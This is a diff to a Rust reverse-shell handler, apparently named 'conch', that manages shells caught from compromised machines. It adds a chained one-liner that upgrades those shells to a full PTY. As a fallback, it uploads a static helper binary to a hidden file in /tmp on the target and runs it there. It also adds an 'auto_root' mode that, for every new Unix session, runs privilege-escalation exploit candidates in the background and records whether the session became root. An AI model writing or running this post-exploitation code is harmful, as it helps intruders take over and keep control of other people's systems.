@@ -56,14 +56,32 @@ pub const PROBE_COMMAND: &str = "echo __CONCH_PROBE__; uname -s 2>/dev/null; who
 const PROBE_WAIT: Duration = Duration::from_millis(3000);
 /// Idle gap after which probe output is considered complete.
 const PROBE_IDLE: Duration = Duration::from_millis(450);
-/// Best-effort Unix PTY upgrade: python3 -> python -> script (util-linux) -> script (BSD) -> true.
-pub const UPGRADE_COMMAND: &str = "python3 -c 'import pty;pty.spawn(\"/bin/sh\")' 2>/dev/null || python -c 'import pty;pty.spawn(\"/bin/sh\")' 2>/dev/null || script -qc /bin/sh /dev/null 2>/dev/null || script -q /dev/null /bin/sh 2>/dev/null || true";
-const UPGRADE_SETTLE_IDLE: Duration = Duration::from_millis(250);
-const UPGRADE_SETTLE_MAX: Duration = Duration::from_millis(1000);
+/// Full-TTY upgrade, native strategies tried in order. The first launcher that exists is
+/// `exec`'d, so the outer non-PTY shell is replaced and the socket is owned by the PTY:
+/// python3 (PATH, /usr/bin, /usr/local/bin) -> python -> script (util-linux) -> script (BSD) ->
+/// busybox script -> socat. Prefers bash when present and forces a sane `TERM` so readline,
+/// colours and full-screen tools work instead of a `dumb` terminal.
+pub const UPGRADE_COMMAND: &str = r#"export TERM="${TERM:-xterm-256color}"; [ "$TERM" = dumb ] && export TERM=xterm-256color; CONCH_SH=/bin/sh; [ -x /bin/bash ] && CONCH_SH=/bin/bash; [ -x /usr/bin/bash ] && CONCH_SH=/usr/bin/bash; if command -v python3 >/dev/null 2>&1; then exec python3 -c 'import pty;pty.spawn("'"$CONCH_SH"'")'; fi; if [ -x /usr/bin/python3 ]; then exec /usr/bin/python3 -c 'import pty;pty.spawn("'"$CONCH_SH"'")'; fi; if [ -x /usr/local/bin/python3 ]; then exec /usr/local/bin/python3 -c 'import pty;pty.spawn("'"$CONCH_SH"'")'; fi; if command -v python >/dev/null 2>&1; then exec python -c 'import pty;pty.spawn("'"$CONCH_SH"'")'; fi; if command -v script >/dev/null 2>&1; then script -qc "$CONCH_SH" /dev/null 2>/dev/null && exit; script -q -c "$CONCH_SH" /dev/null 2>/dev/null && exit; script -q /dev/null "$CONCH_SH" 2>/dev/null && exit; fi; if command -v busybox >/dev/null 2>&1; then busybox script -q -c "$CONCH_SH" /dev/null 2>/dev/null && exit; fi; if command -v socat >/dev/null 2>&1; then exec socat - EXEC:"$CONCH_SH",pty,stderr,setsid,sigint,sane; fi"#;
+/// Static PTY launchers embedded in the binary (built from `src/pty/conch-pty.c` with musl).
+/// Used as a last resort when the target has no python / script / socat / busybox script
+/// (e.g. a bare Alpine or distroless-ish container): conch uploads the helper to /tmp and
+/// execs it, which allocates a real PTY and runs bash/sh on it.
+const PTY_HELPER_X86_64: &[u8] = include_bytes!("pty/conch-pty-x86_64");
+const PTY_HELPER_AARCH64: &[u8] = include_bytes!("pty/conch-pty-aarch64");
+const PTY_HELPER_CHUNK: usize = 4096;
+const PTY_HELPER_CMD_TIMEOUT_MS: u64 = 15_000;
+const UPGRADE_SETTLE_IDLE: Duration = Duration::from_millis(300);
+const UPGRADE_SETTLE_MAX: Duration = Duration::from_millis(2500);
 const TTY_CHECK_TIMEOUT_MS: u64 = 4000;
+/// Default PTY geometry applied after the upgrade; `Attach` and `Resize` update it to the
+/// operator's real terminal size.
+pub const DEFAULT_PTY_COLS: u16 = 200;
+pub const DEFAULT_PTY_ROWS: u16 = 50;
 /// TTY check run after the upgrade attempt. Gives the fresh PTY a sane window size first so
 /// the line discipline echoes long commands in readable wrapped lines instead of garbage.
 pub const TTY_CHECK_COMMAND: &str = "stty cols 200 rows 50 2>/dev/null; tty";
+/// Forces a usable `TERM` (a `dumb`/empty TERM means no readline, no colours, no TUI).
+const TERM_FIX_COMMAND: &str = "export TERM=\"${TERM:-xterm-256color}\"; [ \"$TERM\" = dumb ] && export TERM=xterm-256color; true";
 
 /// Largest control request line accepted (bytes).
 const MAX_CONTROL_LINE: usize = 8 * 1024 * 1024;
@@ -84,6 +102,9 @@ pub struct ListenConfig {
     pub control: String,
     pub log_dir: PathBuf,
     pub auto_upgrade: bool,
+    /// When true, every new Unix session is escalated autonomously as soon as it connects
+    /// (`conch root` runs in the background; the report is written to `<log-dir>/<id>-root.json`).
+    pub auto_root: bool,
 }
 
 // ---------------------------------------------------------------------------
@@ -745,36 +766,132 @@ async fn probe_windows_details(session: &Session) -> (String, String, String) {
     parse_windows_probe(&String::from_utf8_lossy(&raw))
 }
 
-/// Best-effort PTY upgrade for Unix shells. The caller holds `cmd_lock`.
-async fn upgrade_pty(session: &Session) {
-    let Some(mut rx) = session.subscribe() else {
-        return;
-    };
-    if session
-        .write_bytes(format!("{UPGRADE_COMMAND}\n").as_bytes())
-        .await
-        .is_err()
-    {
-        return;
-    }
-    // Give the upgrade command time to spawn the inner shell / fail; never wait long.
-    let _ = collect_idle(&mut rx, UPGRADE_SETTLE_MAX, UPGRADE_SETTLE_IDLE).await;
-    let Ok(check) = session
+/// Run the TTY probe: is the session's shell on a PTY right now?
+async fn is_tty_now(session: &Session) -> bool {
+    match session
         .run_locked(
             TTY_CHECK_COMMAND,
             Duration::from_millis(TTY_CHECK_TIMEOUT_MS),
         )
         .await
-    else {
-        return;
-    };
-    if !check.timed_out && looks_like_tty(&check.output) {
-        session.update_info(|info| {
-            info.tty = true;
-            info.shell = "pty".into();
-            info.upgraded = true;
-        });
+    {
+        Ok(check) => !check.timed_out && looks_like_tty(&check.output),
+        Err(_) => false,
     }
+}
+
+/// Mark a session as a PTY session and apply the default window size.
+async fn mark_pty(session: &Session, upgraded: bool) {
+    let _ = session
+        .run_locked(
+            TTY_CHECK_COMMAND,
+            Duration::from_millis(TTY_CHECK_TIMEOUT_MS),
+        )
+        .await;
+    session.update_info(|info| {
+        info.tty = true;
+        info.shell = "pty".into();
+        info.upgraded = upgraded;
+    });
+}
+
+/// Last-resort full-TTY upgrade for minimal Linux targets (no python / script / socat):
+/// upload the embedded static PTY helper for the target's architecture to /tmp, make it
+/// executable and run it. Returns true when the session is a PTY afterwards.
+async fn try_helper_upgrade(session: &Session) -> bool {
+    let arch = match session
+        .run_locked(
+            "uname -m 2>/dev/null || echo unknown",
+            Duration::from_millis(4000),
+        )
+        .await
+    {
+        Ok(r) if !r.timed_out => r.output.trim().to_ascii_lowercase(),
+        _ => return false,
+    };
+    let bytes: &[u8] = match arch.as_str() {
+        "x86_64" | "amd64" => PTY_HELPER_X86_64,
+        "aarch64" | "arm64" => PTY_HELPER_AARCH64,
+        _ => return false,
+    };
+    let remote = format!("/tmp/.conch-pty-{}", new_nonce());
+    let b64 = format!("{remote}.b64");
+    let encoded = base64::engine::general_purpose::STANDARD.encode(bytes);
+    let mut first = true;
+    for chunk in encoded.as_bytes().chunks(PTY_HELPER_CHUNK) {
+        let Ok(piece) = std::str::from_utf8(chunk) else {
+            return false;
+        };
+        let op = if first { ">" } else { ">>" };
+        let cmd = format!("printf '%s' '{piece}' {op} {b64}");
+        match session
+            .run_locked(&cmd, Duration::from_millis(PTY_HELPER_CMD_TIMEOUT_MS))
+            .await
+        {
+            Ok(r) if !r.timed_out => {}
+            _ => return false,
+        }
+        first = false;
+    }
+    let finalize = format!(
+        "rm -f {remote}; (base64 -d < {b64} > {remote} 2>/dev/null || base64 --decode < {b64} > {remote} 2>/dev/null || base64 -D < {b64} > {remote} 2>/dev/null || openssl base64 -d -in {b64} -out {remote} 2>/dev/null || busybox base64 -d < {b64} > {remote} 2>/dev/null); \
+         chmod +x {remote} 2>/dev/null; rm -f {b64}; if [ -s {remote} ]; then echo __CONCH_HELPER_READY__; fi"
+    );
+    match session
+        .run_locked(&finalize, Duration::from_millis(30_000))
+        .await
+    {
+        Ok(r) if r.output.contains("__CONCH_HELPER_READY__") => {}
+        _ => return false,
+    }
+    let Some(mut rx) = session.subscribe() else {
+        return false;
+    };
+    // Not `exec`: if the helper cannot run (e.g. /tmp mounted noexec) the outer shell survives.
+    if session
+        .write_bytes(format!("{remote}\n").as_bytes())
+        .await
+        .is_err()
+    {
+        return false;
+    }
+    let _ = collect_idle(&mut rx, UPGRADE_SETTLE_MAX, UPGRADE_SETTLE_IDLE).await;
+    is_tty_now(session).await
+}
+
+/// Full-TTY upgrade for Unix shells. The caller holds `cmd_lock`.
+///
+/// 1. If the shell already has a TTY (e.g. the payload allocated one), just fix `TERM` + size.
+/// 2. Otherwise run the native launcher chain ([`UPGRADE_COMMAND`]).
+/// 3. If the target has no launcher, upload and run the embedded static PTY helper.
+///
+/// Returns true when the session is a PTY afterwards.
+async fn upgrade_pty(session: &Session) -> bool {
+    if is_tty_now(session).await {
+        let _ = session
+            .run_locked(TERM_FIX_COMMAND, Duration::from_millis(3000))
+            .await;
+        mark_pty(session, false).await;
+        return true;
+    }
+    if let Some(mut rx) = session.subscribe() {
+        if session
+            .write_bytes(format!("{UPGRADE_COMMAND}\n").as_bytes())
+            .await
+            .is_ok()
+        {
+            let _ = collect_idle(&mut rx, UPGRADE_SETTLE_MAX, UPGRADE_SETTLE_IDLE).await;
+            if is_tty_now(session).await {
+                mark_pty(session, true).await;
+                return true;
+            }
+        }
+    }
+    if try_helper_upgrade(session).await {
+        mark_pty(session, true).await;
+        return true;
+    }
+    false
 }
 
 /// Probe then (optionally) upgrade a freshly accepted session. Holds `cmd_lock` throughout so
@@ -812,6 +929,39 @@ async fn setup_session(session: Arc<Session>, state: Arc<HandlerState>) {
     if state.auto_upgrade && probe.os == "unix" {
         upgrade_pty(&session).await;
     }
+    drop(_guard);
+    if state.auto_root && probe.os == "unix" {
+        // Autonomous privilege escalation: enumerate, execute the exploit candidates and try
+        // to leave the session as root. Runs in the background; never blocks other sessions.
+        let client = crate::client::ControlClient::new(state.control.clone());
+        let sid = session.id();
+        let log_dir = state.log_dir.clone();
+        tokio::spawn(async move {
+            let opts = crate::autopwn::EscalateOptions::default();
+            match crate::autopwn::escalate(&client, &sid, &opts).await {
+                Ok(esc) => {
+                    if let Ok(text) = serde_json::to_string_pretty(&esc) {
+                        let _ =
+                            tokio::fs::write(log_dir.join(format!("{sid}-root.json")), text).await;
+                    }
+                    match (&esc.method, esc.root) {
+                        (Some(m), true) => eprintln!(
+                            "[conch] auto-root {sid}: ROOT via {} [{}] `{}`{}",
+                            m.title,
+                            m.vector,
+                            m.command,
+                            if esc.session_root { " — session is now root" } else { "" }
+                        ),
+                        _ => eprintln!(
+                            "[conch] auto-root {sid}: not root after {} attempt(s) — see {sid}-root.json",
+                            esc.attempts.len()
+                        ),
+                    }
+                }
+                Err(e) => eprintln!("[conch] auto-root {sid}: {e}"),
+            }
+        });
+    }
 }
 
 // ---------------------------------------------------------------------------
@@ -823,6 +973,9 @@ struct HandlerState {
     next_id: AtomicU64,
     log_dir: PathBuf,
     auto_upgrade: bool,
+    auto_root: bool,
+    /// Actual bound control address, used by the background auto-root task.
+    control: String,
 }
 
 /// Parse a session id such as `s12` into its numeric key.
@@ -1043,6 +1196,47 @@ impl HandlerState {
             ControlRequest::Attach { session } => {
                 ControlResponse::err(format!("attach is handled per connection ({session})"))
             }
+            ControlRequest::Upgrade { session } => match self.get(&session) {
+                Some(sess) => {
+                    let _guard = sess.cmd_lock.lock().await;
+                    if sess.info().os == "windows" {
+                        ControlResponse::ok(
+                            json!({ "session": sess.id(), "tty": sess.info().tty, "upgraded": sess.info().upgraded, "shell": sess.info().shell, "note": "windows session: PTY upgrade is Unix-only" }),
+                        )
+                    } else {
+                        upgrade_pty(&sess).await;
+                        let info = sess.info();
+                        ControlResponse::ok(json!({
+                            "session": info.id, "tty": info.tty, "upgraded": info.upgraded,
+                            "shell": info.shell, "user": info.user,
+                        }))
+                    }
+                }
+                None => ControlResponse::err(format!("unknown session: {session}")),
+            },
+            ControlRequest::Resize {
+                session,
+                rows,
+                cols,
+            } => match self.get(&session) {
+                Some(sess) => {
+                    let rows = rows.clamp(4, 500);
+                    let cols = cols.clamp(20, 1000);
+                    if !sess.info().tty {
+                        ControlResponse::ok(
+                            json!({ "session": sess.id(), "resized": false, "reason": "session has no PTY" }),
+                        )
+                    } else {
+                        let _guard = sess.cmd_lock.lock().await;
+                        let cmd = format!("stty rows {rows} cols {cols} 2>/dev/null; true");
+                        let _ = sess.run_locked(&cmd, Duration::from_millis(4000)).await;
+                        ControlResponse::ok(
+                            json!({ "session": sess.id(), "resized": true, "rows": rows, "cols": cols }),
+                        )
+                    }
+                }
+                None => ControlResponse::err(format!("unknown session: {session}")),
+            },
         }
     }
 
@@ -1554,6 +1748,8 @@ pub async fn run_listener(cfg: ListenConfig) -> Result<(), String> {
         next_id: AtomicU64::new(1),
         log_dir: log_dir.clone(),
         auto_upgrade: cfg.auto_upgrade,
+        auto_root: cfg.auto_root,
+        control: control_addr.clone(),
     });
     let (shutdown_tx, shutdown_rx) = watch::channel(false);
 
